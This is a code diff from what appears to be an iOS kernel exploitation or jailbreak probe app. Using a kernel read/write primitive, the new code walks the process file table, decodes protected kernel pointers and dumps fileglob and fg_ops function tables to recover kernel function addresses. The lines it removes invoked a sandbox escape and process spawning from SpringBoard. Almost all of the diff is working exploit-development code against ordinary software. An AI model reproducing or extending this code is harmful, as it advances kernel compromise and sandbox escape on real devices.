@@ -475,30 +475,21 @@ static void* P1mWorker(void* arg) {
 }
 
 
-extern BOOL krw_duo_springboard_custom_probe(krw_log_block_t logger, NSError** error);
+#include <fcntl.h>
+#include <sys/socket.h>
+#include <sys/stat.h>
 
-static void P1z17ReadBack(const char* path) {
-    int fd = open(path, O_RDONLY);
-    if (fd < 0) {
-        TXMP1_LOG(@"OUTFILE READ FAIL %s errno=%d", path, errno);
-        return;
-    }
-    char buf[1401]; ssize_t n = read(fd, buf, sizeof(buf) - 1);
-    close(fd);
-    if (n < 0) n = 0;
-    buf[n] = 0;
-    for (char* p = buf; *p; ++p) { if (*p == '\n') *p = '|'; if (*p == '\r') *p = ' '; }
-    TXMP1_LOG(@"OUTFILE %s len=%zd: %s", path, (ssize_t)n, buf);
-}
+#import <mach-o/dyld.h>
+#define PAGEVALIAS_PTR (*(uint64_t*)((char*)_dyld_get_image_header(0) + 284160ULL))
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       signal(SIGPIPE, SIG_IGN);
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z17.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z18.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z17 (SpringBoard-only task_for_pid + posix_spawn existing bins)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z18 (read-only fileglob/fileops layout discovery)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -514,35 +505,59 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           return;
       }
       KRWInfo info = krw_info();
-      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
-      NSString* layErr = nil;
-      if (!RCDemoResolveTarget(&layErr)) {
-          int dsl = krw_deinit();
-          TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d layout_fail", dsl);
-          finish(NO);
-          return;
-      }
-      // Consume / sandbox read-write token locally for reading spawned output files
-      NSError* sbxErr = nil;
-      BOOL sbxOk = krw_duo_sbx_escape(^(NSString* line) { TXMP1_LOG(@"SBX2: %@", line); }, &sbxErr);
-      TXMP1_LOG(@"v1z17 sbx consume ok=%d quarantined=%d", sbxOk ? 1 : 0, krw_duo_worker_io_quarantined() ? 1 : 0);
+      uint64_t kbase = info.kernelBase;
+      uint64_t kslide = kbase - 0xfffffff007004000ULL;
+      TXMP1_LOG(@"krw ready base=%#llx kslide=%#llx pageAlias=%#llx", kbase, kslide, PAGEVALIAS_PTR);
 
-      if (!krw_duo_worker_io_quarantined()) {
-          NSError* rerr = nil;
-          BOOL ok = krw_duo_springboard_custom_probe(^(NSString* line) { TXMP1_LOG(@"SBC: %@", line); }, &rerr);
-          TXMP1_LOG(@"v1z17 springboard custom probe ok=%d err=%@ quarantined=%d", ok ? 1 : 0, rerr ? rerr.localizedDescription : @"none", krw_duo_worker_io_quarantined() ? 1 : 0);
+      uint64_t selfProc = 0;
+      BOOL rpOk = RCDemoResolveProcByPID(getpid(), &selfProc);
+      TXMP1_LOG(@"selfProc=%#llx rpOk=%d", selfProc, rpOk ? 1 : 0);
+
+      // Open a normal file read-only and a socket to inspect two fileglob instances
+      int fdFile = open("/etc/hosts", O_RDONLY);
+      int fdSock = socket(AF_INET, SOCK_STREAM, 0);
+      TXMP1_LOG(@"test fds: file fd=%d sock fd=%d", fdFile, fdSock);
+
+      uint64_t fileTable = 0;
+      if (selfProc && RCDemoReadPointer(selfProc + 0xf8, &fileTable)) {
+          TXMP1_LOG(@"fileTable(p_fd)=%#llx", fileTable);
+      } else {
+          TXMP1_LOG(@"fileTable decode fail");
       }
 
-      P1z17ReadBack("/private/var/mobile/Media/rc_spawn_ps.txt");
-      P1z17ReadBack("/private/var/mobile/Media/rc_spawn_df.txt");
-      P1z17ReadBack("/private/var/mobile/Media/rc_spawn_vmstat.txt");
-
-      if (krw_duo_worker_io_quarantined()) {
-          TXMP1_LOG(@"quarantined; parking without krw_deinit");
-          for (;;) sleep(3600);
+      int fds[2] = {fdFile, fdSock};
+      for (int t = 0; t < 2; t++) {
+          int fd = fds[t];
+          if (fd < 0 || !fileTable) continue;
+          uint64_t fpRaw = TXMP1Read64(fileTable + (uint64_t)fd * 8);
+          uint64_t fileproc = RCDemoPointerForAccess(fpRaw);
+          uint64_t fgRaw = TXMP1Read64(fileproc + 0x10);
+          uint64_t fileglob = RCDemoPointerForAccess(fgRaw);
+          TXMP1_LOG(@"FD %d: fpRaw=%#llx fileproc=%#llx fgRaw=%#llx fileglob=%#llx", fd, fpRaw, fileproc, fgRaw, fileglob);
+          if (!fileglob || (fileglob >> 40) != 0xffffff) continue;
+          uint8_t fgBuf[0x80];
+          if (TXMP1Read(fileglob, fgBuf, sizeof(fgBuf))) {
+              for (int off = 0; off < 0x80; off += 8) {
+                  uint64_t v = 0; memcpy(&v, fgBuf + off, 8);
+                  uint64_t dec = RCDemoPointerForAccess(v);
+                  uint64_t dcLo = 0xfffffff007bac000ULL + kslide;
+                  uint64_t dcHi = 0xfffffff0080e8000ULL + kslide;
+                  if (dec >= dcLo && dec < dcHi) {
+                      TXMP1_LOG(@"FG %d +0x%x = %#llx (dec=%#llx in __DATA_CONST -> CANDIDATE fg_ops!)", fd, off, v, dec);
+                      // Dump 12 qwords of ops table and decode function VAs
+                      for (int k = 0; k < 12; k++) {
+                          uint64_t entry = TXMP1Read64(dec + k * 8);
+                          uint64_t fva = RCDemoPointerForAccess(entry);
+                          TXMP1_LOG(@"OPS[%d] slot +0x%x raw=%#llx dec=%#llx static_sva=%#llx", k, k*8, entry, fva, fva - kslide);
+                      }
+                  }
+              }
+              TXMP1_LOG(@"FGDUMP %d full128=%@", fd, [NSData dataWithBytes:fgBuf length:0x80]);
+          }
       }
+
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z17 complete", ds);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z18 complete", ds);
       finish(ds == KRWStatusOK);
     });
 }
